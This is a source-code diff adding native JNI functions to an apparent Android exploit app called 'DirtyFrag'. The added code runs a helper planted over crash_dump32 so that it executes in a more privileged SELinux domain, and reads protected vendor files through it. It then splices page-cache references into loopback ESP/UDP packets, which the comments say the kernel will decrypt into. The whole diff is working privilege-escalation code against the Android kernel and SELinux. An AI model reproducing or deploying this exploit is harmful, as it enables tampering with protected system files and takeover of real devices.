@@ -25,6 +25,7 @@
 #include <jni.h>
 #include <netinet/in.h>
 #include <stdint.h>
+#include <stdio.h>
 #include <string.h>
 #include <sys/socket.h>
 #include <sys/uio.h>
@@ -137,5 +138,183 @@ Java_io_github_ghostlock_dace_DirtyFrag_nativeSendEsp(
     (*env)->ReleaseStringUTFChars(env, path, p);
     if (rc == 0) LOGI("sent spi=%u encap=%d sender=%d off=%d", (unsigned) spi,
                       encap_port, sender_port, offset);
+    return rc;
+}
+
+/* ---- crash_dump bridge (steps 2 and 3) -----------------------------------
+ *
+ * Everything above writes into a file this app can open itself.  vendor_file is
+ * different: untrusted_app is denied on it, so the page that must end up in the
+ * socket cannot be produced by us at all.  Upstream's answer is to put a small
+ * static ELF ("splicehelper") at offset 0 of crash_dump32: the file keeps its
+ * crash_dump_exec label, so exec'ing it lands in the crash_dump domain, which is
+ * allowed to open vendor_file.  The helper then either reads 16 bytes and writes
+ * them to fd 0, or splices 16 bytes of the vendor file into fd 1.
+ *
+ * The helper is aarch64, ET_EXEC, no PT_INTERP -- the kernel loads it directly,
+ * so the 32-bit userspace is irrelevant.  Its argv contract is upstream's:
+ *     argv[0] = "crashdump64" (never parsed)
+ *     argv[1] = decimal file offset
+ *     argv[2] = target path
+ *     argv[3] = "r" in read mode, absent in splice mode
+ *
+ * We fork()/waitpid() rather than vfork(CLONE_VFORK|CLONE_VM): the parent has to
+ * hold still until the helper has put its 16 bytes in the pipe anyway, and a
+ * plain fork from a JVM thread is one less way to deadlock.  The child touches
+ * nothing but dup2/execv/_exit.
+ */
+#include <sys/wait.h>
+
+static int run_helper(const char *helper, const char *target, long offset,
+                      int pipe_fd, int read_mode) {
+    char offstr[24];
+    snprintf(offstr, sizeof offstr, "%ld", offset);
+
+    pid_t pid = fork();
+    if (pid < 0) {
+        LOGE("fork: %s", strerror(errno));
+        return -errno;
+    }
+    if (pid == 0) {
+        if (dup2(pipe_fd, read_mode ? 0 : 1) < 0) _exit(1);
+        char *argv[5];
+        argv[0] = (char *) "crashdump64";
+        argv[1] = offstr;
+        argv[2] = (char *) target;
+        argv[3] = read_mode ? (char *) "r" : NULL;
+        argv[4] = NULL;
+        execv(helper, argv);
+        _exit(127);
+    }
+
+    int st = 0;
+    while (waitpid(pid, &st, 0) < 0) {
+        if (errno != EINTR) return -errno;
+    }
+    if (!WIFEXITED(st)) {
+        LOGI("helper died: status=0x%x", st);
+        return -1000 - (WIFSIGNALED(st) ? WTERMSIG(st) : 0);
+    }
+    return WEXITSTATUS(st);
+}
+
+/* 16 bytes of a vendor_file at `offset`, read in the crash_dump domain.
+ * Returns null on failure; the reason is in logcat.  Exit codes 1/2/3 are
+ * upstream's and mean: open failed / read short / write to pipe short. */
+JNIEXPORT jbyteArray JNICALL
+Java_io_github_ghostlock_dace_DirtyFrag_nativeReadViaHelper(
+        JNIEnv *env, jclass cls, jstring helper, jstring target, jint offset) {
+    (void) cls;
+    const char *h = (*env)->GetStringUTFChars(env, helper, NULL);
+    const char *t = (*env)->GetStringUTFChars(env, target, NULL);
+    jbyteArray out = NULL;
+
+    int p[2];
+    if (h && t && pipe(p) == 0) {
+        int rc = run_helper(h, t, offset, p[1], 1);
+        close(p[1]);
+        if (rc == 0) {
+            uint8_t buf[16];
+            ssize_t n = read(p[0], buf, 16);
+            if (n == 16) {
+                out = (*env)->NewByteArray(env, 16);
+                if (out) (*env)->SetByteArrayRegion(env, out, 0, 16, (const jbyte *) buf);
+            } else {
+                LOGI("bridge read at %d: %zd bytes", offset, n);
+            }
+        } else {
+            LOGI("bridge read at %d: helper rc=%d", offset, rc);
+        }
+        close(p[0]);
+    } else if (h && t) {
+        LOGE("pipe: %s", strerror(errno));
+    }
+
+    if (t) (*env)->ReleaseStringUTFChars(env, target, t);
+    if (h) (*env)->ReleaseStringUTFChars(env, helper, h);
+    return out;
+}
+
+/* One ESP datagram whose ciphertext is a page of `target`, with the page
+ * supplied by the helper (the app cannot open the file).
+ * Same 40-byte layout as send_one(): SPI | Seq | IV | ciphertext. */
+JNIEXPORT jint JNICALL
+Java_io_github_ghostlock_dace_DirtyFrag_nativeSendEspViaHelper(
+        JNIEnv *env, jclass cls, jint encap_port, jint spi, jint sender_port,
+        jstring helper, jstring target, jint offset, jint seq, jbyteArray iv) {
+    (void) cls;
+    const char *h = (*env)->GetStringUTFChars(env, helper, NULL);
+    const char *t = (*env)->GetStringUTFChars(env, target, NULL);
+    if (!h || !t) return -1;
+
+    jsize ivlen = (*env)->GetArrayLength(env, iv);
+    if (ivlen != 16) {
+        (*env)->ReleaseStringUTFChars(env, target, t);
+        (*env)->ReleaseStringUTFChars(env, helper, h);
+        return -2;
+    }
+    jbyte *ivb = (*env)->GetByteArrayElements(env, iv, NULL);
+    int rc = 0;
+
+    int sk = socket(AF_INET, SOCK_DGRAM, 0);
+    if (sk < 0) { rc = -4; goto out; }
+    int one = 1;
+    setsockopt(sk, SOL_SOCKET, SO_REUSEADDR, &one, sizeof one);
+
+    struct sockaddr_in src;
+    memset(&src, 0, sizeof src);
+    src.sin_family = AF_INET;
+    src.sin_port = htons((uint16_t) sender_port);
+    src.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+    if (bind(sk, (struct sockaddr *) &src, sizeof src) < 0)
+        LOGI("bind :%d failed: %s (continuing)", sender_port, strerror(errno));
+
+    struct sockaddr_in dst;
+    memset(&dst, 0, sizeof dst);
+    dst.sin_family = AF_INET;
+    dst.sin_port = htons((uint16_t) encap_port);
+    dst.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+    if (connect(sk, (struct sockaddr *) &dst, sizeof dst) < 0) {
+        LOGE("connect :%d: %s", encap_port, strerror(errno));
+        rc = -5; goto out_sk;
+    }
+
+    int p[2];
+    if (pipe(p) < 0) { rc = -10; goto out_sk; }
+
+    uint8_t hdr[24];
+    uint32_t a_spi = htonl((uint32_t) spi);
+    uint32_t a_seq = htonl((uint32_t) seq);
+    memcpy(hdr + 0, &a_spi, 4);
+    memcpy(hdr + 4, &a_seq, 4);
+    memcpy(hdr + 8, ivb, 16);
+    struct iovec iov = { .iov_base = hdr, .iov_len = 24 };
+    if (vmsplice(p[1], &iov, 1, SPLICE_F_GIFT) != 24) {
+        LOGE("vmsplice: %s", strerror(errno));
+        rc = -11; goto out_pipe;
+    }
+
+    int hrc = run_helper(h, t, offset, p[1], 0);
+    if (hrc != 0) {
+        LOGE("helper splice at %d: rc=%d", offset, hrc);
+        rc = -14; goto out_pipe;
+    }
+    // Read end -> socket: the 16 bytes the helper spliced in are still a page
+    // reference, which is exactly the frag the kernel will decrypt into.
+    ssize_t n = splice(p[0], NULL, sk, NULL, 40, 0);
+    if (n != 40) {
+        LOGE("splice pipe->udp: %zd (%s)", n, strerror(errno));
+        rc = -13;
+    }
+
+out_pipe:
+    close(p[0]); close(p[1]);
+out_sk:
+    close(sk);
+out:
+    (*env)->ReleaseByteArrayElements(env, iv, ivb, JNI_ABORT);
+    (*env)->ReleaseStringUTFChars(env, target, t);
+    (*env)->ReleaseStringUTFChars(env, helper, h);
+    if (rc == 0) LOGI("bridge sent spi=%u encap=%d off=%d", (unsigned) spi, encap_port, offset);
     return rc;
 }
